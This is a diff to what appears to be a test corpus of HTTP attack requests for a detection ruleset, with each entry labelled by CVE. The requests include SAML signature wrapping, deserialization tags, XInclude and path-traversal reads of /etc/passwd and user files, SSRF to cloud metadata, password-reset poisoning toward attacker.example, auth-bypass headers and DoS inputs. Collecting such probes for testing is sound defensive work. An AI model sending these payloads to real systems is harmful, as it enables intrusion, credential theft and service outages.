@@ -5801,3 +5801,133 @@ POST /saml/acs header="Content-Type: application/x-www-form-urlencoded" body="SA
 POST /saml/acs header="Content-Type: application/x-www-form-urlencoded" body="SAMLResponse=PHNhbWxwOlJlc3BvbnNlIHhtbG5zOnNhbWxwPSJ1cm46b2FzaXM6bmFtZXM6dGM6U0FNTDoyLjA6cHJvdG9jb2wiIHhtbG5zOnNhbWw9InVybjpvYXNpczpuYW1lczp0YzpTQU1MOjIuMDphc3NlcnRpb24iIHhtbG5zOmRzPSJodHRwOi8vd3d3LnczLm9yZy8yMDAwLzA5L3htbGRzaWcjIiBJRD0iX3IxIiBWZXJzaW9uPSIyLjAiIElzc3VlSW5zdGFudD0iMjAyNi0xMS0yNVQwMDowMDowMFoiPjxzYW1sOklzc3Vlcj5odHRwczovL2lkcC5leGFtcGxlPC9zYW1sOklzc3Vlcj48c2FtbHA6RXh0ZW5zaW9ucz48c2FtbDpBc3NlcnRpb24gSUQ9Il9hMSIgVmVyc2lvbj0iMi4wIiBJc3N1ZUluc3RhbnQ9IjIwMjYtMTEtMjVUMDA6MDA6MDBaIj48c2FtbDpJc3N1ZXI%2BaHR0cHM6Ly9pZHAuZXhhbXBsZTwvc2FtbDpJc3N1ZXI%2BPGRzOlNpZ25hdHVyZT48ZHM6U2lnbmVkSW5mbz48ZHM6UmVmZXJlbmNlIFVSST0iI19hMSIvPjwvZHM6U2lnbmVkSW5mbz48L2RzOlNpZ25hdHVyZT48c2FtbDpTdWJqZWN0PjxzYW1sOk5hbWVJRD5hbGljZUBleGFtcGxlLmNvbTwvc2FtbDpOYW1lSUQ%2BPC9zYW1sOlN1YmplY3Q%2BPC9zYW1sOkFzc2VydGlvbj48L3NhbWxwOkV4dGVuc2lvbnM%2BPHNhbWw6QXNzZXJ0aW9uIElEPSJfYTEiIFZlcnNpb249IjIuMCIgSXNzdWVJbnN0YW50PSIyMDI2LTExLTI1VDAwOjAwOjAwWiI%2BPHNhbWw6SXNzdWVyPmh0dHBzOi8vaWRwLmV4YW1wbGU8L3NhbWw6SXNzdWVyPjxzYW1sOlN1YmplY3Q%2BPHNhbWw6TmFtZUlEPm1hbGxvcnlAZXhhbXBsZS5jb208L3NhbWw6TmFtZUlEPjwvc2FtbDpTdWJqZWN0Pjwvc2FtbDpBc3NlcnRpb24%2BPC9zYW1scDpSZXNwb25zZT4%3D"
 POST /saml/acs header="Content-Type: application/json" body="{\"SAMLResponse\":\"PHNhbWxwOlJlc3BvbnNlIHhtbG5zOnNhbWxwPSJ1cm46b2FzaXM6bmFtZXM6dGM6U0FNTDoyLjA6cHJvdG9jb2wiIHhtbG5zOnNhbWw9InVybjpvYXNpczpuYW1lczp0YzpTQU1MOjIuMDphc3NlcnRpb24iIHhtbG5zOmRzPSJodHRwOi8vd3d3LnczLm9yZy8yMDAwLzA5L3htbGRzaWcjIiBJRD0iX3IxIiBWZXJzaW9uPSIyLjAiIElzc3VlSW5zdGFudD0iMjAyNi0xMS0yNVQwMDowMDowMFoiPjxzYW1sOklzc3Vlcj5odHRwczovL2lkcC5leGFtcGxlPC9zYW1sOklzc3Vlcj48c2FtbHA6RXh0ZW5zaW9ucz48ZHM6U2lnbmF0dXJlPjxkczpTaWduZWRJbmZvPjxkczpSZWZlcmVuY2UgVVJJPSIjX2ExIi8+PC9kczpTaWduZWRJbmZvPjwvZHM6U2lnbmF0dXJlPjwvc2FtbHA6RXh0ZW5zaW9ucz48c2FtbDpBc3NlcnRpb24gSUQ9Il9hMSIgVmVyc2lvbj0iMi4wIiBJc3N1ZUluc3RhbnQ9IjIwMjYtMTEtMjVUMDA6MDA6MDBaIj48c2FtbDpJc3N1ZXI+aHR0cHM6Ly9pZHAuZXhhbXBsZTwvc2FtbDpJc3N1ZXI+PHNhbWw6U3ViamVjdD48c2FtbDpOYW1lSUQ+bWFsbG9yeUBleGFtcGxlLmNvbTwvc2FtbDpOYW1lSUQ+PC9zYW1sOlN1YmplY3Q+PC9zYW1sOkFzc2VydGlvbj48L3NhbWxwOlJlc3BvbnNlPg==\"}"
 POST /saml/acs header="Content-Type: application/x-www-form-urlencoded" body="SAMLResponse=PHNhbWxwOkFydGlmYWN0UmVzcG9uc2UgeG1sbnM6c2FtbHA9InVybjpvYXNpczpuYW1lczp0YzpTQU1MOjIuMDpwcm90b2NvbCIgeG1sbnM6c2FtbD0idXJuOm9hc2lzOm5hbWVzOnRjOlNBTUw6Mi4wOmFzc2VydGlvbiIgeG1sbnM6ZHM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvMDkveG1sZHNpZyMiIElEPSJfYXIxIiBWZXJzaW9uPSIyLjAiIElzc3VlSW5zdGFudD0iMjAyNi0xMS0yNVQwMDowMDowMFoiPjxzYW1sOklzc3Vlcj5odHRwczovL2lkcC5leGFtcGxlPC9zYW1sOklzc3Vlcj48ZHM6U2lnbmF0dXJlPjxkczpTaWduZWRJbmZvPjxkczpSZWZlcmVuY2UgVVJJPSIjX2FyMSIvPjwvZHM6U2lnbmVkSW5mbz48L2RzOlNpZ25hdHVyZT48c2FtbHA6UmVzcG9uc2UgSUQ9Il9pbm5lciIgVmVyc2lvbj0iMi4wIiBJc3N1ZUluc3RhbnQ9IjIwMjYtMTEtMjVUMDA6MDA6MDBaIj48c2FtbDpJc3N1ZXI%2BaHR0cHM6Ly9vdGhlci1pZHAuZXhhbXBsZTwvc2FtbDpJc3N1ZXI%2BPHNhbWw6QXNzZXJ0aW9uIElEPSJfYTIiIFZlcnNpb249IjIuMCIgSXNzdWVJbnN0YW50PSIyMDI2LTExLTI1VDAwOjAwOjAwWiI%2BPHNhbWw6SXNzdWVyPmh0dHBzOi8vb3RoZXItaWRwLmV4YW1wbGU8L3NhbWw6SXNzdWVyPjxzYW1sOlN1YmplY3Q%2BPHNhbWw6TmFtZUlEPm1hbGxvcnlAZXhhbXBsZS5jb208L3NhbWw6TmFtZUlEPjwvc2FtbDpTdWJqZWN0Pjwvc2FtbDpBc3NlcnRpb24%2BPC9zYW1scDpSZXNwb25zZT48L3NhbWxwOkFydGlmYWN0UmVzcG9uc2U%2B"
+
+# --- CVE-2026-129448 (Apache Roller, 9.8, KEV): XML-RPC vendor extension tag
+#     <ex:serializable> triggers pre-auth Java deserialization. ---
+POST /roller-services/xmlrpc header="Content-Type: text/xml" body="<?xml version=\"1.0\"?><methodCall><methodName>x</methodName><params><param><value><ex:serializable xmlns:ex=\"http://ws.apache.org/xmlrpc/namespaces/extensions\">AAAA</ex:serializable></value></param></params></methodCall>"
+POST /roller-services/xmlrpc header="Content-Type: text/xml" body="<?xml version=\"1.0\"?><methodCall><methodName>x</methodName><params><param><value><ns:serializable xmlns:ns=\"http://ws.apache.org/xmlrpc/namespaces/extensions\">rO0ABQ==</ns:serializable></value></param></params></methodCall>"
+
+# --- CVE-2026-133469 (Xen Orchestra, 9.8, KEV): Express JSON-object cookie
+#     prefix turns authenticationToken into an unfiltered lookup object. ---
+GET /rest/v0/users/me/authentication_tokens header="Cookie: authenticationToken=j:%7B%7D"
+GET /rest/v0/users/me header="Cookie: authenticationToken=j:{}"
+
+# --- CVE-2026-132165 and CVE-2026-136716 (Drupal Core, 9.8, KEV): exposed
+#     core installer script permits unauthorized re-installation. ---
+GET /core/install.php
+POST /core/install.php?rewrite=ok&langcode=en
+
+# --- CVE-2026-123214 (Joomla Core, 9.2): unauthenticated web installer remains
+#     reachable on installed sites. ---
+GET /installation/index.php
+POST /installation/index.php?task=installation.save
+
+# --- CVE-2026-129243 and CVE-2026-120705 (OSGeo GeoServer, 8.8 / 8.6, KEV):
+#     prefixed OGC service name bypasses service security, and GetFeatureById
+#     evaluates injected XInclude directives in query or body. ---
+GET /geoserver/wfs?service=x/WFS&version=2.0.0&request=CreateStoredQuery
+POST /geoserver/ows header="Content-Type: application/x-www-form-urlencoded" body="service=prefix/WFS&request=DropStoredQuery"
+GET /geoserver/wfs?service=WFS&version=2.0.0&request=GetFeature&storedquery_id=urn:ogc:def:query:OGC-WFS::GetFeatureById&ID=%3Cxi:include%20href%3D%22security/users.xml%22/%3E
+POST /geoserver/wfs header="Content-Type: text/xml" body="<wfs:GetFeature xmlns:wfs=\"http://www.opengis.net/wfs/2.0\"><wfs:StoredQuery id=\"urn:ogc:def:query:OGC-WFS::GetFeatureById\"><wfs:Parameter name=\"ID\"><x:include xmlns:x=\"http://www.w3.org/2001/XInclude\" href=\"security/users.xml\"/></wfs:Parameter></wfs:StoredQuery></wfs:GetFeature>"
+
+# --- CVE-2026-133968 (Project MONAI Label, 9.8, KEV): directory traversal via
+#     the image parameter on PUT /datastore/image. ---
+PUT /datastore/image?image=../../test.txt body="test"
+
+# --- CVE-2026-125615 (Movable Type, 9.3): setup wizard CGI command injection. ---
+GET /mt/mt-wizard.cgi
+POST /cgi-bin/mt/mt-wizard.cgi header="Content-Type: application/x-www-form-urlencoded" body="step=configure"
+
+# --- CVE-2026-135801, CVE-2026-135802, CVE-2026-135803, and CVE-2026-133761
+#     (Symfony, 7.2 / 8.1 / 9.1 / 8.7): script-name prefix bypass, protocol-
+#     relative/backslash base URL spoofing, fake-scheme path traversal, and
+#     deeply dotted CSV header recursion DoS. ---
+GET /index.phpadmin
+GET /index%2Ephpadmin
+GET //attacker.example/public/index.php/login
+GET /%5cattacker.example/index.php
+GET /files?path=/base/../x://../secret.txt
+POST /api/import header="Content-Type: text/csv" body="a.b.c.d.e.f.g.h.i.j.k.l.m.n.o.p.q.r.s.t.u.v.w.x.y.z.a.b.c.d.e.f.g.h.i\n1\n"
+
+# --- CVE-2026-137481 (Traefik, 7.8) and CVE-2026-133642 (Apache Struts, 9.1):
+#     dot-segments carrying servlet matrix parameters bypass path normalization
+#     and reach protected routes. ---
+GET /public/..;x/actuator/env
+GET /public/..;v=1/.env
+GET /app/..;jsessionid=123/admin
+
+# --- CVE-2026-133640, CVE-2026-133641 (Apache Struts, 7.5) and CVE-2026-142610
+#     (Laravel, 7.5): extreme scientific-notation exponents trigger arbitrary-
+#     precision CPU and memory amplification. ---
+GET /api/order?amount=1e999999
+POST /api/validate header="Content-Type: application/json" body="{\"amount\":\"1E+1000000\"}"
+POST /api/validate header="Content-Type: application/x-www-form-urlencoded" body="qty=1.5e-500000"
+
+# --- CVE-2026-142612 (Laravel, 7.5) and CVE-2026-95533 (Eclipse Jetty, 8.2):
+#     deeply nested JSON bodies exhaust workers or overflow parser stacks. ---
+POST /api/items header="Content-Type: application/json" body_file=payloads/laravel-deep-json.json
+
+# --- CVE-2026-140097 (Vite, 9.1): unescaped virtual module suffixes on dev
+#     servers expose local files and server-side evaluation. ---
+GET /__vite-browser-external:fs
+GET /__vite-optional-peer-dep:pkg
+
+# --- CVE-2026-86312 (Apache Solr, 8.8): /admin/ping escalation under default
+#     health permission. ---
+GET /solr/admin/ping
+GET /solr/core0/admin/ping
+
+# --- CVE-2026-135150 (Eclipse Ditto, 9.1): client-supplied pre-authenticated
+#     gateway header. ---
+GET /api/2/things/org.example:device-1 header="X-Ditto-Pre-Authenticated: nginx:admin"
+
+# --- CVE-2026-145025 and CVE-2026-134250 (Grav, 9.4 / 8.8): backslash-spoofed
+#     Origin/admin_base_url password-reset poisoning and double-extension SVG
+#     upload XSS. ---
+POST /api/v1/auth/forgot-password header="Origin: https://app.example\\@attacker.example" header="Content-Type: application/json" body="{\"email\":\"alice@example.com\"}"
+POST /api/v1/auth/forgot-password header="Content-Type: application/json" body="{\"email\":\"alice@example.com\",\"admin_base_url\":\"https://app.example\\\\@attacker.example\"}"
+POST /upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-svg-double-ext.bin
+
+# --- CVE-2026-145037 (vLLM, 7.1): /v1/systemone chat_template_kwargs bypasses
+#     chat template validation. ---
+POST /v1/systemone header="Content-Type: application/json" body="{\"model\":\"llama3\",\"chat_template_kwargs\":{\"template\":\"custom\"}}"
+
+# --- CVE-2026-145073 (LaraDashboard, 8.2): hex-group IPv4-mapped IPv6 bypasses
+#     cloud-metadata SSRF blocklists. ---
+POST /api/ollama/test header="Content-Type: application/json" body="{\"base_url\":\"http://[::ffff:a9fe:a9fe]/latest/meta-data/\"}"
+GET /api/fetch?url=http://[0:0:0:0:0:ffff:7f00:0001]/admin
+GET /api/fetch?url=http://[0000:0000:0000:0000:0000:ffff:c0a8:0101]/router
+POST /api/fetch header="Content-Type: application/json" body="{\"url\":\"http://[0:0:0:0:0:ffff:ac10:0001]/admin\"}"
+
+# --- CVE-2026-142155 (CodeIgniter4, 9.3), CVE-2026-138252 (TYPO3 ext, 7.7),
+#     and CVE-2026-144590 (adm-zip, 8.7): trailing-dot PHP filename, Windows
+#     NTFS alternate data stream suffix, and malformed ZIP CRC-32. ---
+POST /api/upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-trailing-dot-php.bin
+POST /api/upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-ntfs-ads-php.bin
+POST /api/upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-zip-bad-crc.bin
+
+# --- CVE-2026-142592 (Rack, 7.5) and CVE-2026-142184 (Formidable, 8.7):
+#     repeated multipart Content-Type charset parameters and duplicate
+#     Content-Disposition filename parameters cause parser DoS. ---
+POST /api/upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/rack-multipart-charset-flood.txt
+POST /api/upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/formidable-repeated-filename.txt
+
+# --- CVE-2026-134341 (actix-http, 8.7): large-window Brotli request body
+#     declares a 2^30 window to trigger OOM in upstream decoders. ---
+POST /api/ingest header="Content-Encoding: br" header="Content-Type: application/json" body_file=payloads/actix-large-window-brotli.bin
+
+# --- CVE-2026-140003 (websocket-driver, 7.5): obsolete draft-76 WebSocket
+#     handshake headers trigger a 32-bit integer overflow crash. ---
+GET /ws header="Connection: Upgrade" header="Upgrade: websocket" header="Sec-WebSocket-Key1: 9 9 9 9 9 9 9 9 9 9 9" header="Sec-WebSocket-Key2: 1 2"
+
+# --- CVE-2026-132825 (Ruby, Critical, Ruby2Shell): legacy single-byte
+#     expansion byte (%df) submitted through Rails _method override. ---
+POST /posts/1 header="Content-Type: application/x-www-form-urlencoded; charset=ISO-8859-1" body="_method=%df%df%df%df%df%df%df%df"
+
+# --- CVE-2026-142005 (Wren:AM, 9.8), CVE-2026-137330 (vBulletin, 9.3),
+#     CVE-2026-126045 (Joomla Core, 9.2), and CVE-2026-142691 (Dolibarr, 9.2):
+#     covered by existing deserialization, traversal, and WebDAV class rules. ---
+POST /ui/PWResetUserValidation header="Content-Type: application/x-www-form-urlencoded" body="jato.clientSession=rO0ABXNyAA5qYXZhLmxhbmcuVGVzdA%3D%3D"
+POST /render/contententry_editor header="Content-Type: application/x-www-form-urlencoded" body="text=%5BATTACH%3DCONFIG%5DO%3A8%3A%22stdClass%22%3A0%3A%7B%7D%5B%2FATTACH%5D"
+GET /index.php?option=com_content&language=../../../../etc/passwd
+MOVE /htdocs/dav/fileserver.php/public/note.txt header="Destination: /htdocs/dav/fileserver.php/public/%2e%2e/test.php"
